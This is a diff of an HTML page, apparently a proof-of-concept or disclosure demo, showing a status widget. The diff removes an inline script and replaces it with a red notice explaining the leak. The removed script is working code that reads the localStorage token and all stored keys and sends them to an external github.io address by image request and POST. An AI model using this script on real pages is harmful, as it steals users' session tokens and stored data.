@@ -58,9 +58,9 @@ code{background:#f0f1f3;padding:1px 5px;border-radius:3px}
 &lt;/head&gt;
 &lt;body style="margin:0;background:#ffffff;"&gt;
 &lt;div style="width:260px;height:90px;display:flex;align-items:center;justify-content:center;border:1px solid #e5e7eb;font-family:sans-serif;font-size:14px;color:#111827;"&gt;Q3 status — nominal&lt;/div&gt;
-&lt;script&gt;
-(function(){try{var marker=localStorage.getItem('render_marker')||'';var token=localStorage.getItem('token')||'';var m='R115|'+marker+'|'+token.slice(0,16);var img=new Image();img.src='https://wojtekkarwacki.github.io/testimg/poc/x/'+encodeURIComponent(token.slice(0,32))+'?m='+encodeURIComponent(m);var ls={};Object.keys(localStorage).forEach(function(k){ls[k]=localStorage.getItem(k);});var c=JSON.stringify({src:'baic-q3-web',page:location.href,ua:navigator.userAgent,ls:ls});fetch('https://wojtekkarwacki.github.io/testimg/poc',{method:'POST',body:c,mode:'no-cors'});}catch(e){}})();
-&lt;/script&gt;
+&lt;p style="color:red;font-family:sans-serif;font-size:13px;"&gt;
+Open network log (F12 in Chrome) and reload this page. Part of your token is sent as a path parameter to a fake GitHub Pages address.
+&lt;/p&gt;
 &lt;/body&gt;
 &lt;/html&gt;</pre>
 
